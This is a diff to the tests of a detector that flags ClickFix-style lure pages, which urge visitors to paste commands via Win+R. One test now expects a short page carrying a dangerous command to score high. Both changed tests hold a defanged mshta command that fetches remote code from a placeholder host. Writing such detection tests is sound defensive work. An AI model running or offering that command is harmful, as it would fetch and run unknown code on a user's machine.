@@ -71,8 +71,14 @@ describe('analyzePageText', () => {
     assert.equal(text.slice(f.span[0], f.span[1]), 'VERIFY you are HUMAN');
   });
   test('educational pages are capped at medium', () => {
-    const v = ag.analyzePageText(`Researchers say ClickFix malware campaigns ask victims to press Win+R, Ctrl+V and Enter to verify they are human.\n${arm('msh¦ta https://example.test/a')}`);
+    const v = ag.analyzePageText('Researchers say ClickFix malware campaigns ask victims to press Win+R, Ctrl+V and Enter to verify they are human.');
     assert.equal(v.level, 'medium');
+    assert.ok(ids(v).includes('page.educational'));
+  });
+  test('0.1.34: a short page that carries a dangerous command is capped at high, not medium', () => {
+    // A lure page can write the same strong words; only a long article (see round4-0.1.34.test.ts) keeps the medium cap.
+    const v = ag.analyzePageText(`Researchers say ClickFix malware campaigns ask victims to press Win+R, Ctrl+V and Enter to verify they are human.\n${arm('msh¦ta https://example.test/a')}`);
+    assert.equal(v.level, 'high');
     assert.ok(ids(v).includes('page.educational'));
   });
   test('shared AI chat pages raise instructions to high', () => {
